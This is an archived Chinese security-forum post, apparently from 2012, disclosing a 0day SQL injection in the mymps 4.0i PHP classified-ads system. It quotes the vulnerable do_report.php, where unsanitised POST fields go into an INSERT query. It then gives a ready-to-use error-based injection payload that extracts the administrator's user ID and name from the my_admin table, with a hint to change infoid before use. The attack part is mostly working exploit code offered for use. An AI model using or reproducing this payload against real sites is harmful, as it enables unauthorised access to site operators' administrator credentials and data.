@@ -1,0 +1,169 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>蚂蚁php分类信息系统 mymps 4.0i utf版0Day</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>蚂蚁php分类信息系统 mymps 4.0i utf版0Day</h1>
+
+<div class="meta">
+
+作者：xiaoxiaoabc
+
+<br>
+
+发布时间：2012-11-25 17:56:06
+
+<br>
+
+浏览：4052
+
+&nbsp;&nbsp;
+
+评论：16
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">蚂蚁php分类信息系统 mymps 4.0i utf版0Day</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2012-11-25 17:56:06</span>
+<span class="meta_comments"><a href="articles-21109.html#comments">16</a></span>
+                        <span class="meta_author"><a href="members-profile-5967.html" title="xiaoxiaoabc" rel="author" class="article-meta-data"><i class="fa fa-user"></i>xiaoxiaoabc</a></span>
+                        <span class="meta_eyes">4052</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">Team ：CodePlay<br>
+<br>
+原因：<br>
+老婆说自己月经怎么还不来呢，急死了。。。突然老婆月经来了。囧，这是事实。。。<br>
+老婆说：“你个屌丝，懂什么是月经么。”<br>
+作者说：“不懂！”。<br>
+老婆说“那你去做你屌丝应该做的事情吧，必须先把我送回去，不然你让我自己走，我会晕倒的！”。我流泪了。<br>
+谢谢老婆,你原谅我是一位屌丝。<div id="code0"><pre><code class="php">文件do_report.php<br>
+<br>
+&lt;?php<br>
+!defined('IN_MYMPS') &amp;&amp; exit('FORBIDDEN');<br>
+require_once MYMPS_DATA."/config.db.php";<br>
+require_once MYMPS_INC."/db.class.php";<br>
+$ip &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp;&nbsp;&nbsp;= GetIP();<br>
+$infoid&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp;&nbsp;&nbsp;= isset($_POST['infoid']) &nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;? intval($_POST['infoid'])&nbsp;&nbsp;: '';<br>
+$infotitle&nbsp; &nbsp; &nbsp; &nbsp;&nbsp;&nbsp;= isset($_POST['infotitle']) ? trim($_POST['infotitle']) : ''; //<br>
+ $content&nbsp; &nbsp; &nbsp; &nbsp;&nbsp;&nbsp;= isset($_POST['content']) ? trim($_POST['content']) : '';//<br>
+$report_type = isset($_POST['report_type']) ? trim($_POST['report_type']) : '';//<br>
+<br>
+if(mymps_count("info_report","WHERE infoid = '$infoid' AND ip = '$ip' AND pubtime &gt; '".mktime(0,0,0)."'") &gt; 0){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; echo "&lt;center style=\"color:red; font-weight:bold\"&gt;操作失败，该信息您已经举报过了！&lt;/font&gt;";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; exit;<br>
+}<br>
+$db-&gt;query("INSERT INTO `{$db_mymps}info_report` (report_type,content,infoid,infotitle,ip,pubtime)VALUES('$report_type','$content','$infoid','$infotitle','$ip','".$timestamp."')");<br>
+echo "&lt;div style=\"margin:10px 15px\"&gt;&lt;font style=\"color:red; font-size:12px\"&gt;&lt;h1&gt;感谢您的举报 :)&lt;/h1&gt;&lt;br /&gt;● 在".$mymps_global[SiteName]."，每天有数千条违规信息通过用户举报被删除。&lt;br /&gt;&lt;br /&gt;● 如果你是不小心点错了举报按钮，别担心。只有当一个信息收到一定数量的举报时才会被删除。&lt;/font&gt;&lt;/div&gt;";<br>
+?&gt;</code></pre></div>一看都是注入 //<br>
+然后看看是哪个文件<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1211/1211251752dd36136abc7d6ced.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1211/1211251752dd36136abc7d6ced.jpg" class="size-full visible animated" width="480px"></a></div><br>
+上图就是问题所在<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1211/12112517548eb6d7e58556640b.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1211/12112517548eb6d7e58556640b.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+利用代码如下:<div id="code1"><pre><code class="php">代码如下<br>
+part=do_report&amp;infoid=87382231&amp;infotitle=123','ip1',(select%201%20from(select%20count(*),concat((select%20(select%20(SELECT%20concat(0x6F756F757E,userid,0x2D,uname,0x7E31)%20FROM%20my_admin%20where id=1))%20from%20information_schema.tables%20limit%200,1),floor(rand(0)*2))x%20from%20information_schema.tables%20group%20by%20x)a))#&amp;report_type=2&amp;content=asasas<br>
+infoid需要修改下，不然，你懂的。哈哈。</code></pre></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/59/67_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5967.html"><span>xiaoxiaoabc</span></a><span class="posts">68篇文章</span><span class="posts">777篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
